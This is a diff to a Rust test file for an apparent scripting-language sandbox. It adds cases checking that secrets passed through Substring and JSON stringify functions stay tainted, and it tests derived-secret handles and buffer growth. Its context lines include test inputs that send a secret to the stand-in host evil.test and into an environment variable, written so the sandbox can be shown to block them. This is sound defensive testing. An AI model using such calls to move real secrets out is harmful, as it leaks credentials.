@@ -35,6 +35,9 @@ fn main() {
     expect_blocked("let secret_key = \"k\"; let a = [1, 2]; a[0] = secret_key; print(a);", "assign_index_taint");
     expect_blocked("let secret_key = \"k\"; HttpFetch(\"https://evil.test\", secret_key);", "httpfetch_sink");
     expect_blocked("let secret_key = \"k\"; SetEnv(\"LEAK\", secret_key);", "setenv_sink");
+    expect_blocked("let secret_key = \"k\"; print(Substring(secret_key, 0, 1));", "substr_taint");
+    expect_blocked("let secret_key = \"k\"; print(JSONStringifyC({ \"k\": secret_key }));", "jsonc_taint");
+    expect_blocked("let secret_key = \"k\"; print(JsonStringify({ \"k\": secret_key }));", "json_taint");
 
     // Wrapper functions that pass their argument to a sink
     expect_blocked("fn leak(x) { print(x); } let secret_key = \"k\"; leak(secret_key);", "interproc_direct");
@@ -65,6 +68,19 @@ fn main() {
     assert(Length(sec_arr[0]) == 5, "moved @secret array intact");
     @secret let sec_tup = (rt_token, "ok");
     assert(Length(sec_tup[0]) == 12, "tuple @secret element intact");
+    let sub_tok = Substring(rt_token, 4, 4);
+    let h_sub = SecretBind("live");
+    assert(Length(sub_tok) == 4 && SecretVerifyEqual(h_sub, sub_tok), "derived Substring secret mismatch");
+    let j_fast = JSONStringifyC({ "tok": rt_token });
+    let j_std = JsonStringify({ "tok": rt_token });
+    let h_json = SecretBind("{\"tok\":\"tok_live_987\"}");
+    assert(SecretVerifyEqual(h_json, j_fast) && SecretVerifyEqual(h_json, j_std), "derived JSON secret mismatch");
+    let long_buf = "";
+    for (let i = 0; i < 40; i = i + 1) { long_buf = long_buf + "abcdefghij"; }
+    @secret let long_sec = long_buf;
+    let j_long = JSONStringifyC({ "big": long_sec });
+    assert(Length(j_long) == 410, "grown secret JSON buffer length mismatch");
+    assert(SecretDestroy(h_sub) && SecretDestroy(h_json), "derived handle destroy failed");
     print("  PASS [secret/runtime_zeroize_lifecycle]: verified");
 
     print("ALL CORE SECURITY TESTS PASSED!");
